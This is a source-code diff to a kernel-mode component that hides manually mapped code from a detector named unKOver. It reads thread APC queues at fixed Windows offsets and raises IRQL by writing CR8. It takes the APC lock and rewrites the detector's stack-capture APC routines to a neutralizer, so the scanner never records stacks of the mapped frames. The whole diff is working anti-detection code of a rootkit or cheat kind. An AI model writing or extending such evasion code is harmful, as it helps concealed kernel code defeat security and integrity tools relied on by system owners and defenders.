@@ -1179,15 +1179,55 @@ static void PostboxNmiFindDetector(PostboxState* S)
     }
 }
 
-// APC stackwalk countermeasure. unKOver's scanner queues a normal kernel APC
-// (KernelRoutine = UkCaptureStackAPC inside Unkover.sys) to every system thread
-// and captures RtlCaptureStackBackTrace from the APC. Our mapped threads keep
-// kernel APCs disabled while they run mapped code, so the APC stays queued;
-// before the region is left this patch redirects the detector's KernelRoutine
-// to the neutralizer below. The neutralizer frees the KAPC and suppresses the
-// normal routine, so the detector's event is never signaled and no stack is
-// captured. Only KAPCs whose KernelRoutine lies inside the detector image are
-// touched; other kernel APCs are left alone.
+// APC stackwalk countermeasure. unKOver queues a normal kernel APC
+// (KernelRoutine = UkCaptureStackAPC, RundownRoutine = UkRundownAPC,
+// NormalRoutine = UkNormalAPC) to system threads and captures
+// RtlCaptureStackBackTrace from it.
+//
+// unKOver owns the KAPC: KiDeliverApc never frees it. The owner frees it in
+// UkCaptureStackAPC on delivery or in UkRundownAPC on rundown. UkRundownAPC is
+// annotated APC_LEVEL and does exactly ExFreePoolWithTag(Apc, 'rvkU'); it is
+// the correct free-only destructor, not the stack-capturing routine.
+//
+// Inline profile: the channel runs inside the loader's own KAPC at APC_LEVEL.
+// The detector's normal APC cannot be delivered until the bootstrap returns to
+// KiDeliverApc; by then the mapped frames are unwound. Leave it untouched so the
+// owner captures a clean stack, frees the KAPC, and signals its event. No leak,
+// no cap, no patched pointer.
+static uint8_t PostboxApcReadCr8()
+{
+    uint64_t Value = 0;
+    __asm__ __volatile__("mov %%cr8, %0" : "=r"(Value));
+    return (uint8_t) Value;
+}
+
+static void PostboxApcWriteCr8(uint8_t Value)
+{
+    uint64_t Cr8 = Value;
+    __asm__ __volatile__("mov %0, %%cr8" :: "r"(Cr8) : "memory");
+}
+
+// True only for unKOver's free-only UkRundownAPC. The routine's
+// ExFreePoolWithTag immediate is 0x72766B55 ('rvkU'); match
+// `mov edx, 72766B55h` to avoid data false positives.
+static bool PostboxApcVerifiedRundown(uint64_t Routine, uint64_t Base,
+                                      uint64_t Size)
+{
+    if (!Routine || !Base || !Size) return false;
+    if (Routine < Base || Routine >= Base + Size) return false;
+    const uint64_t Remain = Base + Size - Routine;
+    const uint32_t Length = (uint32_t) (Remain < 0x40 ? Remain : 0x40);
+    const auto* Code = (const uint8_t*) (uintptr_t) Routine;
+    for (uint32_t i = 0; i + 5 <= Length; ++i)
+    {
+        if (Code[i] == 0xBA && Code[i + 1] == 0x55 &&
+            Code[i + 2] == 0x6B && Code[i + 3] == 0x76 &&
+            Code[i + 4] == 0x72)
+            return true;
+    }
+    return false;
+}
+
 extern "C" void PostboxApcNeutralRoutine(void* Apc, void** NormalRoutine,
                                          void** NormalContext,
                                          void** SystemArgument1,
@@ -1196,10 +1236,25 @@ extern "C" void PostboxApcNeutralRoutine(void* Apc, void** NormalRoutine,
     (void) NormalContext;
     (void) SystemArgument1;
     (void) SystemArgument2;
+    // KiDeliverApc receives this local copy; null it so the detector's
+    // NormalRoutine (UkNormalAPC) is not called after the KAPC is freed.
     if (NormalRoutine) *NormalRoutine = nullptr;
     auto* S = PostboxStatePtr;
-    if (S && S->Imports.ExFreePool)
+    if (!S || !Apc) return;
+    const uint64_t Base = S->NmiSanitize.DetectorBase;
+    const uint64_t Size = S->NmiSanitize.DetectorSize;
+    const uint64_t Rundown = PostboxReadUnaligned<uint64_t>(
+        (const uint8_t*) Apc + 0x28);
+    if (PostboxApcVerifiedRundown(Rundown, Base, Size))
+    {
+        // Owner's free-only destructor. No ExFreePool import, no stack switch.
+        ((void (*)(void*)) (uintptr_t) Rundown)(Apc);
+        return;
+    }
+#ifndef POSTBOX_INLINE
+    if (S->Imports.ExFreePool)
         ((FnExFreePool) (uintptr_t) PostboxImportFrom(S, S->Imports.ExFreePool))(Apc);
+#endif
 }
 
 extern "C" void PostboxNeutralizeDetectorApcs()
@@ -1212,30 +1267,70 @@ extern "C" void PostboxNeutralizeDetectorApcs()
     const uint64_t Size = S->NmiSanitize.DetectorSize;
     if (!Base || !Size) return;
 
+#ifdef POSTBOX_INLINE
+    // The inline channel is entered through the U-19 KAPC and runs at APC_LEVEL.
+    // A normal kernel APC cannot be delivered until we return to KiDeliverApc;
+    // the mapped frames are gone by then. Leave it to the owner.
+    if (PostboxApcReadCr8() >= 1) return;
+#endif
+
     // Current KTHREAD from KPCR; 19041 layout: KTHREAD+0x98 = ApcState,
     // ApcListHead[KernelMode] = +0x00, KAPC.ApcListEntry = +0x10,
-    // KAPC.KernelRoutine = +0x20.
+    // KAPC.KernelRoutine = +0x20, KAPC.RundownRoutine = +0x28.
     const uint64_t Kpcr = __readmsr(0xC0000101);
     auto* Thread = *(uint8_t**) (uintptr_t) (Kpcr + 0x188);
     if (!Thread) return;
-    auto* Head = (_LIST_ENTRY*) (uintptr_t) (Thread + 0x98);
-    auto* Entry = Head->Flink;
-    for (uint32_t i = 0; i < 64 && Entry && Entry != Head; ++i)
+
+    const uint8_t OldIrql = PostboxApcReadCr8();
+    if (OldIrql > 1) return;
+    PostboxApcWriteCr8(2);
+    auto* Lock = (volatile uint64_t*) (uintptr_t) (Thread + 0x40);
+    uint32_t Spin = 0;
+    while (__atomic_exchange_n(Lock, 1, __ATOMIC_ACQUIRE))
     {
-        auto* Next = Entry->Flink;
-        auto* Apc = (uint8_t*) (uintptr_t) Entry - 0x10;
-        const uint64_t KernelRoutine = PostboxReadUnaligned<uint64_t>(Apc + 0x20);
-        if (KernelRoutine >= Base && KernelRoutine < Base + Size)
+        if (++Spin > 100000)
         {
-            PostboxWriteUnaligned<uint64_t>(
-                Apc + 0x20, (uint64_t) (uintptr_t) &PostboxApcNeutralRoutine);
-#ifdef NMI_PROBE
-            __atomic_add_fetch(&S->NmiSanitize.ApcNeutralized, 1,
-                               __ATOMIC_ACQ_REL);
-#endif
+            PostboxApcWriteCr8(OldIrql);
+            return;
         }
-        Entry = Next;
+        __builtin_ia32_pause();
     }
+
+    const uint64_t Heads[2] = {
+        (uint64_t) (uintptr_t) (Thread + 0x98),
+        (uint64_t) (uintptr_t) (Thread + 0x258)
+    };
+    for (uint32_t h = 0; h < 2; ++h)
+    {
+        auto* Head = (_LIST_ENTRY*) (uintptr_t) Heads[h];
+        auto* Entry = Head->Flink;
+        for (uint32_t i = 0; i < 64 && Entry && Entry != Head; ++i)
+        {
+            auto* Next = Entry->Flink;
+            auto* Apc = (uint8_t*) (uintptr_t) Entry - 0x10;
+            const uint64_t KernelRoutine = PostboxReadUnaligned<uint64_t>(Apc + 0x20);
+            const uint64_t RundownRoutine = PostboxReadUnaligned<uint64_t>(Apc + 0x28);
+            const uint8_t Type = PostboxReadUnaligned<uint8_t>(Apc + 0x00);
+            const uint8_t ApcMode = PostboxReadUnaligned<uint8_t>(Apc + 0x51);
+            const uint8_t Inserted = PostboxReadUnaligned<uint8_t>(Apc + 0x52);
+
+            if (Type == 0x12 && ApcMode == 0 && Inserted &&
+                KernelRoutine >= Base && KernelRoutine < Base + Size &&
+                PostboxApcVerifiedRundown(RundownRoutine, Base, Size))
+            {
+                PostboxWriteUnaligned<uint64_t>(
+                    Apc + 0x20, (uint64_t) (uintptr_t) &PostboxApcNeutralRoutine);
+#ifdef NMI_PROBE
+                __atomic_add_fetch(&S->NmiSanitize.ApcNeutralized, 1,
+                                   __ATOMIC_ACQ_REL);
+#endif
+            }
+            Entry = Next;
+        }
+    }
+
+    __atomic_store_n(Lock, 0, __ATOMIC_RELEASE);
+    PostboxApcWriteCr8(OldIrql);
 }
 
 // E5: KeEnterCriticalRegion decrements the per-thread KTHREAD.KernelApcDisable
